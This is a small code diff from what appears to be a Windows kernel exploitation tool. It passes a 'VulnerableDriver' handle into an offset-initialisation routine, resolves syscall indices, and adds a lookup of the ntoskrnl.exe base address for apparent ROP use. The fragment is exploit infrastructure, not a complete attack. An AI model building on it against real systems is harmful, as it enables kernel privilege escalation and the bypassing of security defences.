@@ -19,7 +19,7 @@
         return false; \
     }
 
-bool initoffset(kerneloffsets & offsets, bool rop) {
+bool initoffset(VulnerableDriver &driver, kerneloffsets & offsets, bool rop) {
     printf("[*] Initializing Dynamic Offset Engine...\n");
 
     ntstructs::NtoskrnlStructWalker w;
@@ -84,6 +84,11 @@ bool initoffset(kerneloffsets & offsets, bool rop) {
     uint32_t sysno = *(uint32_t*)((uint8_t*)stub + 4);
     offsets.Syscall_NtSetQuotaInformationFile = sysno;
     printf("[+] NtSetQuotaInformationFile Syscall Index: 0x%x\n", sysno);
+
+
+    UINT64 ntso = getkrnlbase(driver, offsets, "ntoskrnl.exe");
+    offsets.NTOSKRNLbase = ntso;
+    printf("[+] ntoskrnl base at: %llx", ntso);
 
 
 
